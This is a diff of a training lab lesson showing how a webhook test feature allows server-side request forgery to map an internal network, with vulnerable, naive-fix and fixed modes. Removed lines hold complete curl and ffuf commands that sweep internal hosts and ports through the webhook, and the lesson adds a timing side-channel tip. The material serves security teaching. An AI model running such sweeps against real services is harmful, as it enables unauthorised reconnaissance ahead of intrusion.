@@ -22,25 +22,43 @@ guide-5-field: endpoint
 guide-5-submit: default
 guide-6-field: endpoint
 guide-6-submit: default
-guide-11-field: customer
-guide-12-field: secret
+guide-10-field: customer
+guide-11-field: secret
+guide-11-submit: default
+guide-12-field: endpoint
 guide-12-submit: default
 guide-13-field: endpoint
 guide-13-submit: default
-guide-14-field: endpoint
-guide-14-submit: default
-guide-20-field: customer
-guide-21-field: secret
-guide-21-submit: default
-guide-22-field: endpoint
-guide-22-submit: default
-guide-23-field: endpoint
-guide-23-submit: default
+guide-16-field: customer
+guide-17-field: secret
+guide-17-submit: default
+guide-18-field: endpoint
+guide-18-submit: default
+guide-1-why: Anna Berg, an ordinary customer. Her username.
+guide-2-why: Her password. She lands on Send a test event: the worker POSTs a small event to the endpoint she types, and the page says how that went.
+guide-3-why: Ops by its internal name: "Delivered: HTTP 404 from 10.69.0.20 port 80". No page, but the status and the address that answered: a web server lives at 10.69.0.20.
+guide-4-why: The same host, port 81: "(7) Failed to connect … Couldn't connect to server". The host is there, nothing listens on that port.
+guide-5-why: An address nobody uses: "(28) … Timeout was reached" after a second. No host answered at all.
+guide-6-why: Redis's port: "(52) Empty reply from server". Something listens and hung up on the web request. Open, closed and absent read differently.
+guide-7-why: So a program can map the network. The attacker box signs in as Anna and keeps her session in ~/vulnerable.jar.
+guide-8-why: sweep.py runs ffuf over hosts 1 to 30 on port 80, four at a time, and keeps every answer that is not a timeout: 10.69.0.10, .12, .20 and .21.
+guide-9-why: Twelve common ports on those four hosts: 10.69.0.10:4000 is the fetch worker, 10.69.0.20:80 Ops and 10.69.0.21:6379 Redis. The next attack knows where to aim.
+guide-10-why: Naive hides curl's error text and the address. Each mode has its own sign-in.
+guide-11-why: Her password.
+guide-12-why: The closed port: "We could not deliver the test event." A closed port and a silent host read the same now: the error text no longer separates them.
+guide-13-why: Ops: "Test event delivered (HTTP 404)." The page still says delivered or not, one bit per address and port.
+guide-14-why: The attacker box signs in for this mode.
+guide-15-why: The port sweep reuses the four hosts and keeps only "delivered": 10.69.0.10:4000 and 10.69.0.20:80. Every service that speaks HTTP is mapped; only Redis hides.
+guide-16-why: Fixed sends test events only to the registered integration, hooks.ledgerly.example. The same sign-in.
+guide-17-why: Her password.
+guide-18-why: Ops: "Webhooks can only go to a registered integration (hooks.ledgerly.example)." Every other endpoint gets the same text, before any connection: nothing to tell apart.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html
 source: fetcher/src/variants/ssrf-port-scan
 ---
 
 ## What
+
+![The A10 network: the webhook test goes from the portal through the fetch worker to every host and port on the backend network, and finds the worker on 4000, Nordvik Ops on 80 and Redis on 6379](/img/diagrams/a10-ssrf-port-scan.svg)
 
 Customers can have the portal send them events: a paid invoice, a new message. Under Integrations,
 Send a test event, they type the address of their webhook endpoint and the portal has Nordvik's fetch
@@ -55,10 +73,9 @@ inside the network: each address and port a customer tries comes back as open, c
 Nothing is read from the internal services (the answer shows no page), but the attacker learns what
 is there, and that is where the next attack aims.
 
-The scans below are bounded: 30 host numbers and 12 ports, four requests at a time. The worker gives
-a silent address one second, and it handles four requests at once, so the ffuf commands use `-t 4`:
-more threads would only be turned away as busy, which would spoil the result. Those bounds belong to
-the lab, not to the lesson.
+The sweeps below are bounded: 30 host numbers and 12 ports. `/opt/tools/sweep.py` runs `ffuf` four
+requests at a time, because the worker handles four at once and turns more away as busy, which would
+spoil the result. Those bounds belong to the lab, not to the lesson.
 
 ## Demo
 
@@ -81,10 +98,10 @@ first lesson, by its internal name:
 http://admin.nordvik.internal/
 ```
 
-"Delivered: HTTP 404 from 10.69.0.20 port 80". The page does not show Ops's page, but it answers
-with the status and the address and port that answered. Ops has nothing at the POSTed address
-(404), and that still proves a web server lives at 10.69.0.20. The same address with another port
-reads differently:
+"Delivered: HTTP 404 from 10.69.0.20 port 80". The page does not show Ops's page, but it answers with
+the status and the address and port that answered: a web server lives at 10.69.0.20. The trace shows
+the same hop: `fetch worker → 10.69.0.20:80 (backend): curl POST http://admin.nordvik.internal/ → 404`.
+The same address with another port reads differently:
 
 ```victim
 http://10.69.0.20:81/
@@ -97,115 +114,88 @@ host is there and nothing listens on port 81. An address nobody uses reads diffe
 http://10.69.0.30/
 ```
 
-"(28) Failed to connect to 10.69.0.30 port 80 after 1000 ms: Timeout was reached": no host answers,
-so the connection was never refused, it just never came back. And a service that is not HTTP at all:
+"(28) Failed to connect to 10.69.0.30 port 80 after 1000 ms: Timeout was reached": no host answers. And
+a service that is not HTTP at all:
 
 ```victim
 http://10.69.0.21:6379/
 ```
 
-"(52) Empty reply from server": something listens on port 6379 and hung up on the web request. That
-is Redis, the cache. Three different answers, and they tell open, closed and absent apart.
+"(52) Empty reply from server": something listens on port 6379 and hung up on the web request. That is
+Redis, the cache. Three different answers, and they tell open, closed and absent apart.
 
-So a program can map the network. From the attacker box, signed in as Anna. First every host number
-in 10.69.0.1 to 10.69.0.30, on port 80; a host that is absent times out, so the sweep keeps only
-the answers that did not:
+So a program can map the network. From the attacker box, signed in as Anna:
 
 ```attacker-terminal
-curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-port-scan/vulnerable/login -d customer=anna.berg -d secret=midsommar-pole-7
+/opt/tools/portal-login.py ssrf-port-scan/vulnerable anna.berg midsommar-pole-7
 ```
+
+First every host number from 10.69.0.1 to 10.69.0.30 on port 80. A host that is absent times out, so the
+sweep keeps every answer that did not:
 
 ```attacker-terminal
-ffuf -s -w /opt/wordlists/a10-hosts.txt -u http://portal:3000/v/ssrf-port-scan/vulnerable/integrations/webhook -X POST -b "$(awk '/nordvik_portal_session/ {print $6 "=" $7}' ~/vulnerable.jar)" -H 'Content-Type: application/x-www-form-urlencoded' -d 'endpoint=http://10.69.0.FUZZ/' -t 4 -fr 'Timeout was reached' | sort -n
+/opt/tools/sweep.py hosts vulnerable
 ```
 
-Four hosts answer: `10`, `12`, `20` and `21`. Keep them, and try twelve common ports on each (48
-requests), looking for the three answers that mean something listens: delivered, or an empty reply
-from a service that is not HTTP:
+`10.69.0.10`, `.12`, `.20` and `.21`: `4 live`. Now twelve common ports on each of those four (48
+requests), keeping the answers that mean something listens (delivered, or an empty reply from a service
+that is not HTTP):
 
 ```attacker-terminal
-printf '10\n12\n20\n21\n' > ~/live.txt
+/opt/tools/sweep.py ports vulnerable
 ```
 
-```attacker-terminal
-ffuf -s -w ~/live.txt:HOST -w /opt/wordlists/a10-ports.txt:PORT -mode clusterbomb -u http://portal:3000/v/ssrf-port-scan/vulnerable/integrations/webhook -X POST -b "$(awk '/nordvik_portal_session/ {print $6 "=" $7}' ~/vulnerable.jar)" -H 'Content-Type: application/x-www-form-urlencoded' -d 'endpoint=http://10.69.0.HOST:PORT/' -t 4 -mr 'Delivered|Empty reply|HTTP/0.9' | awk '{print $3 ":" $6}' | sort -V
-```
-
-`10:4000` is Nordvik's own fetch worker, `20:80` is Ops, and `21:6379` is Redis. Host `12` is up and
-listens on none of the twelve ports: the portal serves only on its customer-facing address, so from
-this side there is nothing to find. The attacker now knows which internal services exist and where to
-send the next request.
+`10.69.0.10:4000  live` is Nordvik's own fetch worker, `10.69.0.20:80` is Ops, and `10.69.0.21:6379` is
+Redis: `3 live`. Host `12` is up and listens on none of the twelve ports: the portal serves only on its
+customer-facing address. The attacker now knows which internal services exist and where to send the
+next request.
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+sign-in.
 
 ```victim
 anna.berg
 ```
-
-and her password:
 
 ```victim
 midsommar-pole-7
 ```
 
-The developer stops showing curl's error text
-and the address. Run two of the same addresses (the first is Ops, the second a closed port):
-
-```victim
-http://admin.nordvik.internal/
-```
-
-"Test event delivered (HTTP 404)." For the closed port:
+The developer stops showing curl's error text and the address. The closed port again:
 
 ```victim
 http://10.69.0.20:81/
 ```
 
-"We could not deliver the test event." There is only one failure text now, so a closed port and a
-silent host read the same. The page still says whether the event was **delivered**, and that is a
-yes or no per address and port. From the attacker box:
+"We could not deliver the test event." There is one failure text now, so a closed port and a silent host
+read the same, and the trick of part 1 is gone. But Ops:
 
-```attacker-terminal
-curl -s -c ~/naive.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-port-scan/naive/login -d customer=anna.berg -d secret=midsommar-pole-7
+```victim
+http://admin.nordvik.internal/
 ```
 
-```attacker-terminal
-ffuf -s -w /opt/wordlists/a10-hosts.txt -u http://portal:3000/v/ssrf-port-scan/naive/integrations/webhook -X POST -b "$(awk '/nordvik_portal_session/ {print $6 "=" $7}' ~/naive.jar)" -H 'Content-Type: application/x-www-form-urlencoded' -d 'endpoint=http://10.69.0.FUZZ/' -t 4 -fr 'Timeout was reached' | wc -l
-```
-
-All 30 host numbers survive the same filter: the failures no longer say "Timeout was reached", so no
-host stands out. The error messages were what separated absent from closed. (Time still does:
-a silent host takes a full second to fail and a closed port answers at once, so a sweep that also
-drops the slow requests with ffuf's `-ft '>900'` would find the live hosts again. Hiding the text is
-not enough.) Take the four hosts anyway, and look for the failure text as before:
+"Test event delivered (HTTP 404)." The page still says whether the event was **delivered**, and that is
+a yes or no per address and port. The attacker box signs in for this mode:
 
 ```attacker-terminal
-printf '10\n12\n20\n21\n' > ~/live.txt
+/opt/tools/portal-login.py ssrf-port-scan/naive anna.berg midsommar-pole-7
 ```
+
+and sweeps the ports of the four hosts part 1 found, keeping only what was delivered:
 
 ```attacker-terminal
-ffuf -s -w ~/live.txt:HOST -w /opt/wordlists/a10-ports.txt:PORT -mode clusterbomb -u http://portal:3000/v/ssrf-port-scan/naive/integrations/webhook -X POST -b "$(awk '/nordvik_portal_session/ {print $6 "=" $7}' ~/naive.jar)" -H 'Content-Type: application/x-www-form-urlencoded' -d 'endpoint=http://10.69.0.HOST:PORT/' -t 4 -mr 'Delivered|Empty reply|HTTP/0.9' | awk '{print $3 ":" $6}' | sort -V
+/opt/tools/sweep.py ports naive
 ```
 
-Nothing prints. Now look for the one thing the page still says, that the event was delivered:
+`10.69.0.10:4000` and `10.69.0.20:80`, `2 live`: every service that speaks HTTP is mapped. Redis, which
+does not speak HTTP, is hidden by this fix, but the attacker knows the rest of the network now, and
+Redis is one `gopher://` lesson away.
 
-```attacker-terminal
-ffuf -s -w ~/live.txt:HOST -w /opt/wordlists/a10-ports.txt:PORT -mode clusterbomb -u http://portal:3000/v/ssrf-port-scan/naive/integrations/webhook -X POST -b "$(awk '/nordvik_portal_session/ {print $6 "=" $7}' ~/naive.jar)" -H 'Content-Type: application/x-www-form-urlencoded' -d 'endpoint=http://10.69.0.HOST:PORT/' -t 4 -mr 'delivered' | awk '{print $3 ":" $6}' | sort -V
-```
-
-`10:4000` and `20:80` come back: every service that speaks HTTP is mapped. Redis, which does not
-speak HTTP, is hidden by this fix, but the attacker knows the rest of the network now, and Redis is
-one `gopher://` lesson away.
-
-**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again.
 
 ```victim
 anna.berg
 ```
-
-and her password:
 
 ```victim
 midsommar-pole-7
@@ -217,38 +207,9 @@ Ops, by its internal name:
 http://admin.nordvik.internal/
 ```
 
-"Webhooks can only go to a registered integration (hooks.ledgerly.example)." Every address gets the
-same text, whatever it is, and the worker makes no connection. The registered endpoint still works:
-
-```victim
-http://hooks.ledgerly.example/nordvik
-```
-
-"Test event delivered (HTTP 200)." From the attacker box, the same scans find nothing, because there
-is nothing to tell apart, and the Ledgerly hook still receives its event:
-
-```attacker-terminal
-curl -s -c ~/fixed.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-port-scan/fixed/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-ffuf -s -w /opt/wordlists/a10-hosts.txt -u http://portal:3000/v/ssrf-port-scan/fixed/integrations/webhook -X POST -b "$(awk '/nordvik_portal_session/ {print $6 "=" $7}' ~/fixed.jar)" -H 'Content-Type: application/x-www-form-urlencoded' -d 'endpoint=http://10.69.0.FUZZ/' -t 4 -fr 'Webhooks can only go to a registered integration'
-```
-
-```attacker-terminal
-printf '10\n12\n20\n21\n' > ~/live.txt
-```
-
-```attacker-terminal
-ffuf -s -w ~/live.txt:HOST -w /opt/wordlists/a10-ports.txt:PORT -mode clusterbomb -u http://portal:3000/v/ssrf-port-scan/fixed/integrations/webhook -X POST -b "$(awk '/nordvik_portal_session/ {print $6 "=" $7}' ~/fixed.jar)" -H 'Content-Type: application/x-www-form-urlencoded' -d 'endpoint=http://10.69.0.HOST:PORT/' -t 4 -fr 'Webhooks can only go to a registered integration' | awk '{print $3 ":" $6}'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-port-scan/fixed/integrations/webhook --data-urlencode endpoint=http://hooks.ledgerly.example/nordvik | grep -o 'Test event delivered (HTTP 200)'
-```
-
-Both sweeps print nothing (every one of the 30 and 48 requests got the refusal), and the last
-fence prints the delivery.
+"Webhooks can only go to a registered integration (hooks.ledgerly.example)." Every address gets the same
+text, whatever it is, and the worker makes no connection, so both sweeps print `0 live`. The registered
+endpoint, `http://hooks.ledgerly.example/nordvik`, still gets its event: "Test event delivered (HTTP 200)."
 
 ## Why
 
@@ -284,7 +245,8 @@ if (answer.failed) return { kind: "webhook", failed: { error: "We could not deli
   the services that speak HTTP, and every other network service is one wrong guess away from one.
 - The time the page took (and the "ms" Vulnerable shows) is a second channel: a refused connection
   returns at once, a silent host after a second. The naive fix does not show it, but a client can
-  time its own request.
+  time its own request: a host sweep that drops the slow answers (ffuf's `-ft '>900'`) finds the four
+  live hosts on Naive again. Hiding the text is not enough.
 
 ## Fix
 
